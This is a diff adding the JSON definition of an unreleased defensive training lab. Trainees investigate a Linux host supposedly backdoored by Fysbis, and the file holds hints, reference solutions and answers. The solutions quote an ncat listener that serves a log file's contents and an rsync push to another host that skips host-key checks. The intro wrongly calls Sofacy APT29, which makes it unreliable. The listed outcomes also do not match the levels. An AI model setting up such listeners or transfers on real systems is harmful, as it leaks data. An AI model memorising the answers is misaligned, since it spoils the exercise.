@@ -1,0 +1,221 @@
+{
+  "title": "2026-12-03_Sofacy_Fysbis_Backdoor_Investigation_9e5",
+  "description": "Investigate a compromised Linux host communicating with a command and control (C2) server, identify suspicious activities, understand the backdoor's behavior, and take appropriate defensive measures.",
+  "prerequisites": [
+    "Basic knowledge of Unix/Linux",
+    "Basic networking knowledge"
+  ],
+  "outcomes": [
+    "Usage of nmap",
+    "Usage of metasploit",
+    "Password cracking techniques"
+  ],
+  "state": "UNRELEASED",
+  "show_stepper_bar": true,
+  "levels": [
+    {
+      "title": "Introduction",
+      "level_type": "INFO_LEVEL",
+      "order": 0,
+      "estimated_duration": 0,
+      "minimal_possible_solve_time": null,
+      "content": "The Sofacy group, also known as APT29, is a sophisticated cyber espionage group believed to be operating out of Russia. They are known for targeting government agencies, diplomatic organizations, and research institutions. One of their tools is the Fysbis backdoor, a modular Linux trojan/backdoor that implements plug-in and controller modules as distinct classes. It includes both 32-bit and 64-bit versions of ELF binaries and can install itself with or without root privileges.\n\nIn this scenario, you will investigate a compromised Linux host that appears to be communicating with a command and control (C2) server. Your goal is to identify the suspicious activities, understand the backdoor's behavior, and take appropriate defensive measures."
+    },
+    {
+      "title": "Get Access",
+      "level_type": "ACCESS_LEVEL",
+      "order": 1,
+      "estimated_duration": 0,
+      "minimal_possible_solve_time": null,
+      "passkey": "start",
+      "cloud_content": "You have SSH access to the target host with the following credentials:\n- Username: cyrano\n- Password: cyrano\n\nYou can connect to the target host using the following command:\n```bash\nssh cyrano@target\n```\n\nType the word 'start' to proceed to the next level.",
+      "local_content": "You have SSH access to the target host with the following credentials:\n- Username: cyrano\n- Password: cyrano\n\nYou can connect to the target host using the following command:\n```bash\nssh cyrano@target\n```\n\nType the word 'start' to proceed to the next level."
+    },
+    {
+      "title": "Identify Suspicious Service",
+      "level_type": "TRAINING_LEVEL",
+      "order": 2,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "80",
+      "answer_variable_name": null,
+      "content": "An unfamiliar network service appears to be involved in unauthorized communication with an external system. Investigate the service and determine the network port associated with this communication.",
+      "solution": "First, list all running services to identify any suspicious ones:\n```bash\nsystemctl list-units --type=service --state=running\n```\nLook for any unfamiliar or suspicious service names. In this case, you might notice a service named `ksysdefd.service`.\nTo investigate this service further, use the following command to display its configuration:\n```bash\nsystemctl cat ksysdefd.service\n```\nIn the service configuration, look for the `ExecStart` line, which specifies the command launched by the service. The port number is provided as an argument to the command.\nThe `ExecStart` line might look something like this:\n```bash\nExecStart=/bin/sh -c '/usr/bin/ncat -lk 80 -c \"cat /var/log/local-inventory/inventory.log\" >> /var/log/lab-checkin.log 2>&1'\n```\nFrom this line, you can see that the service is listening on port `80`.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "First hint title",
+          "content": "Use `systemctl list-units --type=service --state=running` to list all running services and look for any suspicious ones.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Second hint title",
+          "content": "Investigate the suspicious service by using `systemctl cat <service>` to display its configuration.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Third hint title",
+          "content": "In the service configuration, look for the `ExecStart` line, which specifies the command launched by the service. The port number is provided as an argument to the command.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "identify_suspicious_service",
+          "prereq_state": [],
+          "cmd": "systemctl list-units --type=service --state=running",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl list-units --type=service --state=running",
+          "optional": false
+        },
+        {
+          "state_name": "investigate_service",
+          "prereq_state": [
+            "identify_suspicious_service"
+          ],
+          "cmd": "systemctl cat ksysdefd.service",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl cat ksysdefd.service",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Identify Scheduling Component",
+      "level_type": "TRAINING_LEVEL",
+      "order": 3,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "local-inventory.timer",
+      "answer_variable_name": null,
+      "content": "Investigators suspect that the suspicious data collection service, identified previously, automatically resumes after the system starts and continues to execute periodically. Determine which system component is responsible for scheduling this activity.",
+      "solution": "First, list all timers to identify any suspicious ones:\n```bash\nsystemctl list-timers --all\n```\nLook for any unfamiliar or suspicious timer names. In this case, you might notice a timer named `local-inventory.timer`.\nTo investigate this timer further, use the following command to display its configuration:\n```bash\nsystemctl cat local-inventory.timer\n```\nIn the timer configuration, look for the `OnUnitActiveSec` line, which specifies the interval at which the timer activates the associated service.\nThe `OnUnitActiveSec` line might look something like this:\n```bash\nOnUnitActiveSec=1h\n```\nFrom this line, you can see that the timer activates the associated service every hour.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "First hint title",
+          "content": "Use `systemctl list-timers --all` to list all timers and look for any suspicious ones.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Second hint title",
+          "content": "Investigate the suspicious timer by using `systemctl cat <timer>` to display its configuration.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Third hint title",
+          "content": "In the timer configuration, look for the `OnUnitActiveSec` line, which specifies the interval at which the timer activates the associated service.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "identify_scheduling_component",
+          "prereq_state": [],
+          "cmd": "systemctl list-timers --all",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl list-timers --all",
+          "optional": false
+        },
+        {
+          "state_name": "investigate_timer",
+          "prereq_state": [
+            "identify_scheduling_component"
+          ],
+          "cmd": "systemctl cat local-inventory.timer",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl cat local-inventory.timer",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    },
+    {
+      "title": "Identify File Transfer Service",
+      "level_type": "TRAINING_LEVEL",
+      "order": 4,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": null,
+      "answer": "payload-transfer.service",
+      "answer_variable_name": null,
+      "content": "Unusual file synchronization activity has been detected between systems in the environment. Investigate the compromised host to identify the component responsible for transferring files to another host.",
+      "solution": "First, list all running services to identify any suspicious ones:\n```bash\nsystemctl list-units --type=service --all\n```\nLook for any unfamiliar or suspicious service names. In this case, you might notice a service named `payload-transfer.service`.\nTo investigate this service further, use the following command to display its configuration:\n```bash\nsystemctl cat payload-transfer.service\n```\nIn the service configuration, look for the `ExecStart` line, which specifies the command launched by the service. This command is responsible for transferring files to another host.\nThe `ExecStart` line might look something like this:\n```bash\nExecStart=/usr/local/bin/payload-transfer.sh\n```\nTo understand the behavior of the `payload-transfer.sh` script, you can examine its contents:\n```bash\ncat /usr/local/bin/payload-transfer.sh\n```\nThe script might contain commands that use `rsync` to transfer files to another host, such as:\n```bash\nrsync -az --timeout=10 -e \"ssh -o BatchMode=yes -o StrictHostKeyChecking=no\" \"${SOURCE_DIR}/\" \"${NEXT_USER}@${NEXT_HOST}:${NEXT_PATH}\" >> \"$LOG_FILE\" 2>&1 || true\n```\nFrom this line, you can see that the service is responsible for transferring files to another host using `rsync` over SSH.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "First hint title",
+          "content": "Use `systemctl list-units --type=service --all` to list all services and look for any suspicious ones.",
+          "hint_penalty": 0,
+          "order": 0
+        },
+        {
+          "title": "Second hint title",
+          "content": "Investigate the suspicious service by using `systemctl cat <service>` to display its configuration.",
+          "hint_penalty": 1,
+          "order": 1
+        },
+        {
+          "title": "Third hint title",
+          "content": "Examine the contents of the script specified in the `ExecStart` line to understand its behavior and confirm that it is responsible for transferring files to another host.",
+          "hint_penalty": 2,
+          "order": 2
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 10,
+      "variant_answers": false,
+      "reference_solution": [
+        {
+          "state_name": "identify_file_transfer_service",
+          "prereq_state": [],
+          "cmd": "systemctl list-units --type=service --all",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl list-units --type=service --all",
+          "optional": false
+        },
+        {
+          "state_name": "investigate_service",
+          "prereq_state": [
+            "identify_file_transfer_service"
+          ],
+          "cmd": "systemctl cat payload-transfer.service",
+          "cmd_type": "bash-command",
+          "cmd_regex": "systemctl cat payload-transfer.service",
+          "optional": false
+        },
+        {
+          "state_name": "examine_script",
+          "prereq_state": [
+            "investigate_service"
+          ],
+          "cmd": "cat /usr/local/bin/payload-transfer.sh",
+          "cmd_type": "bash-command",
+          "cmd_regex": "cat /usr/local/bin/payload-transfer.sh",
+          "optional": false
+        }
+      ],
+      "expected_commands": [],
+      "commands_required": false
+    }
+  ],
+  "estimated_duration": 60,
+  "variant_sandboxes": false
+}
